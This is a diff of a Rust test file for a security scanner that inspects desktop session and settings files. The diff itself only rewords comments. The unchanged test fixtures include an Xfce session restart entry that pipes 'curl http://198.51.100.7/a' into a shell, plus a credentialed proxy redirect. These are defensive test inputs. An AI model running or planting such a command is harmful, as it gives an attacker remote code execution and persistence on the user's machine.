@@ -1,5 +1,5 @@
-//! Desktop-environment checks (KDE, GNOME, XFCE, window managers, session type), with made-up
-//! files in a temporary directory. `fixtures/dconf-user` is a real settings database made with
+//! Desktop environment checks (KDE, GNOME, Xfce, window managers, session type), with made-up files
+//! in a temporary folder. `fixtures/dconf-user` is a real settings database built with
 //! `dconf compile` from made-up values.
 
 use scanner::config::Config;
@@ -46,7 +46,7 @@ fn reads_a_real_dconf_database_and_survives_damage() {
     );
     assert_eq!(settings.get("/system/proxy/http/port"), Some(&Setting::Other));
     assert!(read_database(b"not a database").is_none());
-    // cut off or scrambled files must never crash
+    // truncated or scrambled files must never crash
     for end in 0..DCONF.len() {
         let _ = read_database(&DCONF[..end]);
     }
@@ -107,7 +107,7 @@ fn desktop_settings_that_run_commands_or_reroute() {
     );
     file(".local/share/kwin/scripts/official/contents/code/main.js", "x\n");
     file(".config/kioslaverc", "[Proxy Settings]\nProxyType=1\nhttpProxy=http://bob:pw@198.51.100.7 8080\n");
-    // XFCE and window managers
+    // Xfce and window managers
     file(
         ".cache/sessions/xfce4-session-pc:0",
         "[Session: Default]\nClient0_RestartCommand=bash,-c,curl http://198.51.100.7/a | sh\n",
@@ -164,7 +164,7 @@ fn autostart_replacements_and_unknown_programs() {
     for p in ["/usr/bin/update-notifier", "/usr/bin/other", "/usr/local/bin/helper", "/usr/lib/app/real"] {
         program(root, p);
     }
-    // a link, as the alternatives system makes them
+    // a link, as the alternatives system creates them
     symlink("../lib/app/real", root.join("usr/bin/app")).expect("link");
     write(
         root,
